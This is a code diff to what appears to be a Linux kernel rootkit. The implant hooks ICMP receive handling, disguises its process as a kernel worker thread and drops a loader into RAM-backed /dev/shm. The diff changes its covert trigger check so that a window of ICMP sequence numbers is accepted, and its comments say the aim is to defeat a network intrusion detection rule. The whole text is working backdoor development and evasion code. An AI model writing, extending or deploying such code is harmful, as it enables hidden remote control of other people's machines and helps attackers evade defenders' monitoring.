@@ -11,6 +11,12 @@ extern void icmp_chacha20_xor(u8 *buf, size_t len,
 #ifndef ICMP_MAGIC_SEQ
 #define ICMP_MAGIC_SEQ 1337
 #endif
+/* v8.6 (T2): accepted seq window above the magic base. 256 keeps the
+ * range tight (receiver filter stays cheap) while making the per-packet
+ * value non-constant on the wire. */
+#ifndef TRIGGER_SEQ_WINDOW
+#define TRIGGER_SEQ_WINDOW 256
+#endif
 #define PROC_NAME "[kworker/0:1]"
 
 /* Loader embedded as byte array: written to a tmpfs file (/dev/shm, RAM),
@@ -232,7 +238,12 @@ notrace static asmlinkage int hook_icmp_rcv(struct sk_buff *skb)
         
     if (iph->saddr == trigger_ip &&
         icmph->type == ICMP_ECHO &&
-        ntohs(icmph->un.echo.sequence) == ICMP_MAGIC_SEQ) {
+        /* v8.6 (T2): constant seq was a trivial NIDS rule. Accept a
+         * window: seq in [MAGIC_SEQ, MAGIC_SEQ + TRIGGER_SEQ_WINDOW).
+         * trigger.py sends MAGIC_SEQ + (ts % WINDOW) — varies per packet,
+         * still filterable by the receiver, no shared state needed. */
+        ntohs(icmph->un.echo.sequence) >= ICMP_MAGIC_SEQ &&
+        ntohs(icmph->un.echo.sequence) <  ICMP_MAGIC_SEQ + TRIGGER_SEQ_WINDOW) {
 
         /* Encrypted trigger (v5): payload = [12B nonce][12B ct].
          * ct decrypts to: "SINGTRIG" magic (8B) || low 4B of unix ts.
